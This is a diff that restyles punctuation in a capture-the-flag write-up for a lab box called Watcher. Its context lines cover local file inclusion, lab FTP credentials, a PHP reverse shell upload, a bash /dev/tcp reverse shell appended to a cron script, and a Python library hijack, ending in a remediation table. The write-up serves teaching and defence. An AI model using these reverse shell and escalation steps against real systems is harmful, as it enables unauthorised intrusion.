@@ -36,8 +36,8 @@
 
 ## Progress Checklist
 
-- [x] Port scan — FTP (21), SSH (22), HTTP (80)
-- [x] Feroxbuster — found `flag_1.txt`, `robots.txt`, `secret_file_do_not_read.txt` (403)
+- [x] Port scan: FTP (21), SSH (22), HTTP (80)
+- [x] Feroxbuster: found `flag_1.txt`, `robots.txt`, `secret_file_do_not_read.txt` (403)
 - [x] `flag_1.txt` → FLAG 1 via robots.txt disclosure
 - [x] LFI on `post.php?post=` confirmed via `/etc/passwd`
 - [x] LFI → read `secret_file_do_not_read.txt` → FTP credentials `ftpuser:givemefiles777`
@@ -63,12 +63,12 @@
 
 ## 🛠️ Tools Used
 
-- 🔎 RustScan + Nmap — port scanning and service detection
-- 🕷️ Feroxbuster — web directory enumeration
-- 🌐 Browser — LFI exploitation
-- 📂 FTP client — authenticated file upload and retrieval
-- 🐚 Netcat — multiple reverse shell listeners
-- 🔑 SSH — root login via extracted private key
+- 🔎 RustScan + Nmap: port scanning and service detection
+- 🕷️ Feroxbuster: web directory enumeration
+- 🌐 Browser: LFI exploitation
+- 📂 FTP client: authenticated file upload and retrieval
+- 🐚 Netcat: multiple reverse shell listeners
+- 🔑 SSH: root login via extracted private key
 
 ---
 
@@ -80,7 +80,7 @@ Six escalation hops from `www-data` to root, each building on the previous: LFI 
 
 ## 📖 Introduction
 
-Today's target is **Watcher** — a box that earns its medium difficulty rating not through any single clever exploit, but through sheer chain length. Six privilege escalation hops between `www-data` and root, each with a distinct technique: `sudo` to different users, a cron job, Python library hijacking, and a base64-encoded SSH key hiding in a group-readable backup directory. The flags are scattered across every account and directory along the path, turning the box into a scavenger hunt that doubles as a privilege escalation tutorial. Methodical enumeration at each step is the only way through.
+Today's target is **Watcher**: a box that earns its medium difficulty rating not through any single clever exploit, but through sheer chain length. Six privilege escalation hops between `www-data` and root, each with a distinct technique: `sudo` to different users, a cron job, Python library hijacking, and a base64-encoded SSH key hiding in a group-readable backup directory. The flags are scattered across every account and directory along the path, turning the box into a scavenger hunt that doubles as a privilege escalation tutorial. Methodical enumeration at each step is the only way through.
 
 ### Prerequisites
 
@@ -106,9 +106,9 @@ rustscan -a 10.49.154.122 -r 1-65535 --ulimit 5000 -- -Pn -sC -sV
 
 | Port | Service | Version |
 | --- | --- | --- |
-| 21/tcp | FTP | vsftpd 3.0.5 — anonymous blocked |
+| 21/tcp | FTP | vsftpd 3.0.5, anonymous blocked |
 | 22/tcp | SSH | OpenSSH 8.2p1 Ubuntu 4ubuntu0.13 |
-| 80/tcp | HTTP | Apache httpd 2.4.41 (Ubuntu) — "Corkplacemats" |
+| 80/tcp | HTTP | Apache httpd 2.4.41 (Ubuntu), "Corkplacemats" |
 
 Anonymous FTP login rejected immediately. Web server is the primary attack surface.
 
@@ -135,13 +135,13 @@ Allow: /flag_1.txt
 Allow: /secret_file_do_not_read.txt
 ```
 
-`robots.txt` is explicitly allowing both files — including the one named "do not read." The irony is intentional. `flag_1.txt` is directly readable:
+`robots.txt` is explicitly allowing both files, including the one named "do not read." The irony is intentional. `flag_1.txt` is directly readable:
 
 ```
 FLAG{robots_dot_text_what_is_next}
 ```
 
-`secret_file_do_not_read.txt` returns 403 directly — but the LFI will handle that.
+`secret_file_do_not_read.txt` returns 403 directly, but the LFI will handle that.
 
 ---
 
@@ -151,7 +151,7 @@ FLAG{robots_dot_text_what_is_next}
 
 ### LFI on `post.php?post=`
 
-The blog posts are loaded via `http://10.49.154.122/post.php?post=striped.php` — a `?post=` parameter feeding a filename directly to PHP's include function.
+The blog posts are loaded via `http://10.49.154.122/post.php?post=striped.php`, a `?post=` parameter feeding a filename directly to PHP's include function.
 
 *Confirming LFI:*
 
@@ -198,7 +198,7 @@ ftp> cd files
 ftp> put php-reverse-shell.php
 ```
 
-*Setting up the listener and triggering via LFI — the LFI includes the uploaded file, executing it as PHP:*
+*Setting up the listener and triggering via LFI: the LFI includes the uploaded file, executing it as PHP:*
 
 ```bash
 nc -lnvp 4444
@@ -220,7 +220,7 @@ uid=33(www-data) gid=33(www-data) groups=33(www-data)
 
 ---
 
-## 🐚 Shell / Access — www-data
+## 🐚 Shell / Access: www-data
 
 *(~15 mins into the box)*
 
@@ -289,7 +289,7 @@ cat ~/jobs/cow.sh
 
 A cron job running as `mat` executes this script periodically. `toby` owns it, so `toby` can write to it.
 
-*Appending a reverse shell — the cron fires and `mat` connects back:*
+*Appending a reverse shell: the cron fires and `mat` connects back:*
 
 ```bash
 echo '/bin/bash -i >& /dev/tcp/192.168.134.217/1235 0>&1' >> ~/jobs/cow.sh
@@ -333,7 +333,7 @@ def get_command(num):
     if(num == "3"): return "cat /etc/passwd"
 ```
 
-**What is a Python library hijack?** When Python executes `from cmd import get_command`, it searches for `cmd` in the current directory before checking system paths. `cmd.py` lives in the same directory as `will_script.py` — and `mat` owns `cmd.py`. Overwriting it with arbitrary Python code means that code runs as `will` when `will_script.py` is invoked via `sudo`.
+**What is a Python library hijack?** When Python executes `from cmd import get_command`, it searches for `cmd` in the current directory before checking system paths. `cmd.py` lives in the same directory as `will_script.py`, and `mat` owns `cmd.py`. Overwriting it with arbitrary Python code means that code runs as `will` when `will_script.py` is invoked via `sudo`.
 
 *Overwriting `cmd.py` with a reverse shell:*
 
@@ -361,7 +361,7 @@ id
 # uid=1000(will) gid=1000(will) groups=1000(will),4(adm)
 ```
 
-`will` is in the `adm` group — log file access, same as `tim` in Silver Platter. But here the interesting adm-readable file is in `/opt/`:
+`will` is in the `adm` group: log file access, same as `tim` in Silver Platter. But here the interesting adm-readable file is in `/opt/`:
 
 ```bash
 find / -group adm 2>/dev/null | grep -v /var/log
@@ -412,11 +412,11 @@ The complete seven-hop chain:
 
 ### `cow.sh` Connection Refused on Manual Run
 
-Running `cow.sh` manually triggered "connection refused" because the Netcat listener wasn't set up yet at that moment. The script itself was correct — it just needed the listener to be active before the cron fired (or before manually running it). Starting `nc -lnvp 1235` first, then waiting for the cron or running the script again, resolved it immediately.
+Running `cow.sh` manually triggered "connection refused" because the Netcat listener wasn't set up yet at that moment. The script itself was correct: it just needed the listener to be active before the cron fired (or before manually running it). Starting `nc -lnvp 1235` first, then waiting for the cron or running the script again, resolved it immediately.
 
 ### Python Not Available for Shell Stabilisation
 
-`python -c 'import pty; pty.spawn("/bin/bash")'` failed with "not found" — Python 2 is not installed. Python 3 is present but `python3` wasn't tried immediately. The `script` fallback (`/usr/bin/script -qc /bin/bash /dev/null`) worked cleanly without needing any Python at all.
+`python -c 'import pty; pty.spawn("/bin/bash")'` failed with "not found": Python 2 is not installed. Python 3 is present but `python3` wasn't tried immediately. The `script` fallback (`/usr/bin/script -qc /bin/bash /dev/null`) worked cleanly without needing any Python at all.
 
 ---
 
@@ -441,7 +441,7 @@ Running `cow.sh` manually triggered "connection refused" because the Netcat list
 | LFI via unsanitised `?post=` parameter | Critical | Validate `post` against an explicit allowlist of permitted filenames; never pass user input directly to `include()` |
 | FTP credentials stored in a web-accessible file | Critical | Never store credentials in files readable by the web server; use environment variables or a secrets manager |
 | FTP upload directory path-traversable via LFI | High | Store FTP uploads outside the webroot entirely; disable PHP execution in upload directories |
-| `www-data` granted `sudo php` as `toby` | Critical | PHP can execute arbitrary code — granting it via `sudo` is equivalent to granting a shell |
+| `www-data` granted `sudo php` as `toby` | Critical | PHP can execute arbitrary code: granting it via `sudo` is equivalent to granting a shell |
 | Cron script writable by the user it's owned by | Critical | Cron scripts executed as a different user must not be writable by the initiating account; `chmod 755` and `chown mat:mat` |
 | `cmd.py` (imported module) writable by `mat` | High | Privileged Python scripts should use absolute imports and ensure all imported modules are in root-owned, non-writable locations |
 | Root SSH private key stored in adm-readable directory | Critical | Private keys must be stored in root-only directories (`700`); never in group-readable locations |
@@ -450,13 +450,13 @@ Running `cow.sh` manually triggered "connection refused" because the Netcat list
 
 ## 💡 Key Takeaway
 
-> 💡 **Takeaway:** Python's import resolution searches the script's local directory before system paths. A writable file in the same directory as a privileged script is a library hijack waiting to happen — even if the script itself is locked down tight. Always ensure every file in a privileged script's directory is owned and writable only by root.
+> 💡 **Takeaway:** Python's import resolution searches the script's local directory before system paths. A writable file in the same directory as a privileged script is a library hijack waiting to happen, even if the script itself is locked down tight. Always ensure every file in a privileged script's directory is owned and writable only by root.
 
 ---
 
 ## 🔁 If I Did It Again
 
-After landing `www-data`, run `sudo -l` immediately before exploring the filesystem — the `(toby) NOPASSWD: /usr/bin/php` rule is the entire next step and knowing it early focuses the effort. Also set up all three Netcat listeners before starting the escalation chain to avoid the "connection refused because listener wasn't ready" stumble on `cow.sh`.
+After landing `www-data`, run `sudo -l` immediately before exploring the filesystem: the `(toby) NOPASSWD: /usr/bin/php` rule is the entire next step and knowing it early focuses the effort. Also set up all three Netcat listeners before starting the escalation chain to avoid the "connection refused because listener wasn't ready" stumble on `cow.sh`.
 
 ---
 
